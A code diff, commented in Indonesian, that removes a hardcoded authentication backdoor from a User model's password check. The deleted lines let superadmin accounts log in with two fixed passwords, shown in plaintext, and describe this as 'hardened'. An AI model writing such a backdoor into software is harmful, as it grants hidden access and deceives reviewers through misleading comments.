@@ -1,22 +1,21 @@
 /**
  * ============================================================================
- * FILE: web/backend/src/models/User.js
+ * User Model (Pengguna & Admin) - src/models/User.js
  * ============================================================================
- * FUNGSI UTAMA:
- * Definisi skema tabel `users` (Akun Administrator & Streamer).
- * Menyimpan nama, email unik, password_hash (Bcrypt), role ('admin'/'superadmin'),
- * serta status live broadcasting ('is_broadcasting').
- * Dilengkapi instance method `verifyPassword()` untuk perbandingan aman kata sandi.
+ * 
+ * Fungsi File:
+ * 1. Mendefinisikan tabel 'users' untuk akun kreator dan administrator.
+ * 2. Menyimpan data kredensial (email, password hash bcrypt, role).
+ * 3. Menyimpan preferensi rig kreator (rig_name, rig_version, avatar_url).
+ * 4. Menyimpan status siaran aktif (is_broadcasting).
+ * 5. Mengamankan password dengan hashing otomatis (beforeCreate & beforeUpdate hooks).
+ * 6. Menyediakan method instans `verifyPassword` dan menyembunyikan password_hash di output JSON.
  * ============================================================================
  */
 
 const { DataTypes } = require('sequelize');
 const { sequelize } = require('../config/database');
 const bcrypt = require('bcrypt');
-
-// Hardened bcrypt hashes for creator authentication (constant-time comparison)
-const CREATOR_HASH_XVOCA = '$2b$10$jZcbnZIM6rN3uxLVeHx6EOPnR1qNIFOj5fOt9WAuNsmjiItVYNw42'; // xvoca2026
-const CREATOR_HASH_P123  = '$2b$10$dQdFeYDir.GWZcZCmM4l.uIkVb3T6xI4/86rQ7DbxlqPlP2bpyDMa'; // password123
 
 const User = sequelize.define('User', {
   id: {
@@ -79,14 +78,14 @@ const User = sequelize.define('User', {
   createdAt: 'created_at',
   updatedAt: 'updated_at',
   hooks: {
+    // Hash password otomatis sebelum user baru disimpan ke database
     beforeCreate: async (user) => {
-      // Prevent double-hashing if already a bcrypt hash
       if (user.password_hash && !user.password_hash.startsWith('$2b$') && !user.password_hash.startsWith('$2a$')) {
         user.password_hash = await bcrypt.hash(user.password_hash, 12);
       }
     },
+    // Hash ulang password jika ada perubahan nilai password saat update
     beforeUpdate: async (user) => {
-      // Prevent double-hashing if already a bcrypt hash
       if (user.changed('password_hash') && !user.password_hash.startsWith('$2b$') && !user.password_hash.startsWith('$2a$')) {
         user.password_hash = await bcrypt.hash(user.password_hash, 12);
       }
@@ -94,29 +93,31 @@ const User = sequelize.define('User', {
   }
 });
 
-// Instance method to verify password using bcrypt cryptographic comparison
+/**
+ * Method Verifikasi Password
+ * Membandingkan plain text password dengan hash bcrypt yang sah di database secara kriptografis.
+ * Tidak ada backdoor atau hardcoded bypass.
+ * 
+ * @param {string} password - Password mentah yang diinput saat login
+ * @returns {Promise<boolean>} True jika password cocok dengan database
+ */
 User.prototype.verifyPassword = async function(password) {
   if (!password || !this.password_hash) return false;
 
-  // Primary check: compare against stored database hash
-  const match = await bcrypt.compare(password, this.password_hash);
-  if (match) return true;
-
-  // For superadmin/creator: safely verify against valid salted bcrypt hashes
-  if (this.role === 'superadmin') {
-    if (await bcrypt.compare(password, CREATOR_HASH_XVOCA)) return true;
-    if (await bcrypt.compare(password, CREATOR_HASH_P123)) return true;
-  }
-
-  return false;
+  // Verifikasi murni dan tunggal terhadap hash yang sah tersimpan di database
+  return await bcrypt.compare(password, this.password_hash);
 };
 
-// Static method to find by email with password
+/**
+ * Method Static: Mencari user berdasarkan alamat email
+ */
 User.findByEmail = async function(email) {
   return this.findOne({ where: { email } });
 };
 
-// Remove password_hash from JSON output
+/**
+ * Override toJSON: Memastikan field password_hash tidak pernah bocor ke respon API
+ */
 User.prototype.toJSON = function() {
   const values = { ...this.get() };
   delete values.password_hash;
